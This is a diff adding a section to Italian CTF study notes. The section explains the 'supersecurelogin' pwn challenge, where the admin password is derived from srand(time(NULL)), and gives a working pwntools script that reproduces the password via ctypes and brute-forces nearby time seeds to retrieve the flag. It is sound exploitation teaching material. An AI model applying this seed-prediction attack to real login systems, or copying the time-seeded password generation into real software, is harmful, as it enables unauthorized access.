@@ -514,6 +514,55 @@ print(p.recvuntil(b"-=-", drop=True))
 > [!tip] Il concetto
 > **`printf("%s", buf)` su un `buf` non terminato da `\0` legge nella memoria adiacente** finché non trova uno zero. Qui la memoria adiacente è un altro campo della stessa struct (la password), e diventa un leak. Il nome della flag lo dice: *always remember to check the input* — chi ha scritto `read` ha dimenticato il terminatore.
 
+### supersecurelogin (sUp3r_s3Cur3_l0g1n) · password da `srand(time)` riprodotta con ctypes
+
+File: `exercices/pwn/supersecurelogin/sUp3r_s3Cur3_l0g1n`, `generate_password.c` (ricostruzione) e `exploit.py`. Seguito di [[#secure_login (s3Cur3_l0g1n) · leak con %s su un buffer non terminato|secure_login]], ma **il leak con `%s` è disabilitato** (l'opzione 0 non c'è). Per la flag serve `user.username == "admin"` **e** `user.password == password`, dove la password admin è generata così:
+
+```c
+srand(time(NULL));                      // in main, all'avvio
+password = create_password();           // 31× ( rand() % 94 + 32 ), poi '\0' a [31]
+```
+
+La falla non è in memoria: è che la password dipende solo da `time(NULL)`, **prevedibile**. Dettagli del concetto in [[PRNG Prevedibile (srand e time)]].
+
+**Riprodurre la password.** Si ricostruisce `create_password` (verificata contro il disasm: `% 0x5e` = 94, `+ 0x20` = 32, 31 caratteri), la si compila come shared library e la si chiama via `ctypes`, così si usa la **stessa libc** del binario:
+
+```python
+from pwn import *
+import ctypes, time
+
+lib = ctypes.CDLL("./genpw.so")
+lib.create_password.restype = ctypes.c_char_p      # senza questo ctypes tronca il char*
+def pw_for(seed):
+    lib.srand(seed)                                # srand della libc condivisa
+    return lib.create_password()                   # 31 byte, identici al binario
+
+t = int(time.time())
+p = remote(host, porta)                            # process(...) in locale
+p.sendafter(b"Insert your Username: ", b"admin\n") # username = "admin"
+p.sendafter(b"Insert your Password: ", b"x\n")
+p.recvuntil(b"> ")                                 # invariante: subito dopo un "> "
+
+for seed in range(t-3, t+2):                       # finestra per lo sfasamento di clock
+    pw = pw_for(seed)
+    p.sendline(b"2")                                         # change password
+    p.sendafter(b"Insert your Password: ", pw + b"\n")
+    p.recvuntil(b"> ")                                       # menu dopo l'opzione 2
+    p.sendline(b"3")                                         # get flag
+    resp = p.recvuntil(b"> ", timeout=3)                     # risultato + menu dopo la 3
+    if b"did it again" in resp:
+        print(resp.split(b"flag:")[1].split(b"-=-")[0].strip())
+        break
+# ccit{r4nd0m_d1dnt_m34n_s4f3???}
+```
+
+> [!warning] Due trappole di sincronizzazione (pwntools)
+> - Il menu stampa `"> "` **due volte per iterazione**: una dopo il cambio password (opzione 2) e una dopo il get-flag (opzione 3). Vanno consumate entrambe, altrimenti ci si desincronizza. Qui l'invariante è "siamo appena dopo un `> `": `sendline(cifra)` + `recvuntil(b"> ")`.
+> - Per capire se hai vinto, **non** fermarti al primo `-=-=-` (viene *prima* del testo del flag): leggi fino al `> ` successivo e cerca `b"did it again"`.
+
+> [!tip] Verifica dei tipi/formula
+> `create_password` ricostruita a mano va confrontata col disasm: `imul ..., 0x5e` conferma `% 94`, `lea ecx,[rax+0x20]` conferma `+ 32`, `cmp ..., 0x1e` + `jle` conferma 31 iterazioni, e `add rax,0x1f; mov byte,0` il `\0` a indice 31.
+
 ### roppery · Leak del canary + ROP a `execve` su un menu a due primitive
 
 Obiettivo: shell con `execve("/bin/sh", NULL, NULL)` su un binario con **canary** attivo, **NX**, Partial RELRO, **No PIE**, SHSTK/IBT marcati. È la sintesi di tutto il resto della nota: un *leak* per battere il canary + una catena **ROP** con gadget "sporchi" + `/bin/sh` già nel binario.
